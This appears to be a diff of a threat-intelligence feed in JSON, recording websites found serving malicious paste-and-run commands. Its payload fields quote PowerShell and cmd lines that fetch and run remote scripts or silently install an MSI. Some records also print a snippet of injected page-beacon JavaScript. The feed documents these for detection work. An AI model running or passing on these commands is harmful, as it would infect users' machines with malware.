@@ -1,5 +1,341 @@
 [
   {
+    "UrlDomain": "www.1170.fr",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/9b4b31a27c6bbdfa"
+    ],
+    "IP": [
+      "145.239.37.162"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=add3164684f61d651fbec01a02f605ce6eb0fcb89f2a5c9a&amp;_v=29957970",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/9b4b31a27c6bbdfa'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/9b4b31a27c6bbdfa"
+    ],
+    "ReportId": "cmxr04tgu039f0oml6x35te2y",
+    "ScannedAt": "2026-12-17T03:30:38.594000+00:00"
+  },
+  {
+    "UrlDomain": "danielleleme.com.br",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "104.21.72.163"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxr046f1038p0oml0y83y59d",
+    "ScannedAt": "2026-12-17T03:30:08.705000+00:00"
+  },
+  {
+    "UrlDomain": "conalai.pro",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxr03z1o03840omlhhny5v7x",
+    "ScannedAt": "2026-12-17T03:29:59.168000+00:00"
+  },
+  {
+    "UrlDomain": "bet888088.com",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "104.21.72.67"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxr03clc037i0omliuk7xun8",
+    "ScannedAt": "2026-12-17T03:29:30.057000+00:00"
+  },
+  {
+    "UrlDomain": "famousfootwear.us",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "whatsjsme.com",
+      "document.head.appendchild"
+    ],
+    "PayloadUrl": [
+      "https://whatsjsme.com",
+      "https://gldenllc.com/epu8z"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797478149974",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2ffamousfootwear.us%2f&amp;ref=&amp;_=1797478151778",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2ffamousfootwear.us%2f&amp;ref=&amp;_=1797478151974",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=click&amp;note=&amp;page=https%3a%2f%2ffamousfootwear.us%2f&amp;ref=&amp;_=1797478153394",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=click&amp;note=&amp;page=https%3a%2f%2ffamousfootwear.us%2f&amp;ref=&amp;_=1797478156579",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\",
+      "https://whatsjsme.com"
+    ],
+    "ReportId": "cmxr034wo036l0omlh1m8cs25",
+    "ScannedAt": "2026-12-17T03:29:20.103000+00:00"
+  },
+  {
+    "UrlDomain": "hancui.com",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxr02w6p03600oml8cby34fx",
+    "ScannedAt": "2026-12-17T03:29:08.782000+00:00"
+  },
+  {
+    "UrlDomain": "dki303.org",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "whatsjsme.com",
+      "document.head.appendchild"
+    ],
+    "PayloadUrl": [
+      "https://whatsjsme.com",
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "104.21.40.117"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797478115840",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797478115842",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2fdki303.org%2f&amp;ref=&amp;_=1797478117365",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2fdki303.org%2f&amp;ref=&amp;_=1797478117520",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=click&amp;note=&amp;page=https%3a%2f%2fdki303.org%2f&amp;ref=&amp;_=1797478119354",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\",
+      "https://whatsjsme.com"
+    ],
+    "ReportId": "cmxr02ck9034x0oml7u5vkvh6",
+    "ScannedAt": "2026-12-17T03:28:43.372000+00:00"
+  },
+  {
+    "UrlDomain": "datadox.news",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "172.67.133.68"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxr025sk034a0omlpcvo2rgb",
+    "ScannedAt": "2026-12-17T03:28:34.601000+00:00"
+  },
+  {
+    "UrlDomain": "exploreyourworld.store",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "whatsjsme.com",
+      "document.head.appendchild"
+    ],
+    "PayloadUrl": [
+      "https://whatsjsme.com",
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "104.21.56.201"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797478072407",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/e.js?_=1797478072409",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2fexploreyourworld.store%2f&amp;ref=&amp;_=1797478075311",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=visit&amp;note=&amp;page=https%3a%2f%2fexploreyourworld.store%2f&amp;ref=&amp;_=1797478075416",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://whatsjsme.com/api/js/beacon/929ca6f2b370481d?event=click&amp;note=&amp;page=https%3a%2f%2fexploreyourworld.store%2f&amp;ref=&amp;_=1797478092926",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\"; (function(){var C=\"929ca6f2b370481d\",B=\"https://whatsjsme[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _rmJs(){try{var cfm=document.getElementById(\"cfm\");if(cfm)cfm.remove();}cat",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\",
+      "https://whatsjsme.com"
+    ],
+    "ReportId": "cmxr01ufd033f0omlecmh1mj4",
+    "ScannedAt": "2026-12-17T03:28:19.811000+00:00"
+  },
+  {
+    "UrlDomain": "exodusbailiffs.com",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "209.59.190.160"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxqzjtgz030a0omlca6r7fz7",
+    "ScannedAt": "2026-12-17T03:14:18.821000+00:00"
+  },
+  {
+    "UrlDomain": "deluxxcouture.com",
+    "DeliveryUrl": [
+      "gldenllc.com"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/ePU8Z"
+    ],
+    "IP": [
+      "66.29.146.72"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxqzjsnk02zz0omlsr1z9hw6",
+    "ScannedAt": "2026-12-17T03:14:17.757000+00:00"
+  },
+  {
     "UrlDomain": "fse-exdigital.com",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -1845,48 +2181,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxo5byjt15pe0omln1hv5gd8",
     "ScannedAt": "2026-12-15T03:32:51.315000+00:00"
-  },
-  {
-    "UrlDomain": "exponent.com.sg",
-    "DeliveryUrl": [
-      "1trues.com"
-    ],
-    "PayloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "IP": [
-      "43.245.109.99"
-    ],
-    "Related": [],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "ReportId": "cmxo4jjhc15i40omlal9rmes4",
-    "ScannedAt": "2026-12-15T03:10:45.431000+00:00"
-  },
-  {
-    "UrlDomain": "igm.mat.br",
-    "DeliveryUrl": [
-      "1trues.com"
-    ],
-    "PayloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://images.unsplash.com/photo-1448932223592-d1fc686e76ea?ixid=m3w0mzuxnjf8mhwxfhnlyxjjahwxmnx8b25saw5ljtiwzwr1y2f0aw9ufgvufdb8fhx8mtc1mzk4ntq5nxww&amp;ixlib=rb-4.1.0&amp;orientation=landscape?fit=crop&amp;crop=entropy%2cfaces&amp;auto=format%2ccompress&amp;w=1280",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
-    "ResolvedDownloadUrl": [
-      "https://1trues.com/x"
-    ],
-    "ReportId": "cmxo4h17m15he0omlct1dlqay",
-    "ScannedAt": "2026-12-15T03:08:48.425000+00:00"
   }
 ]
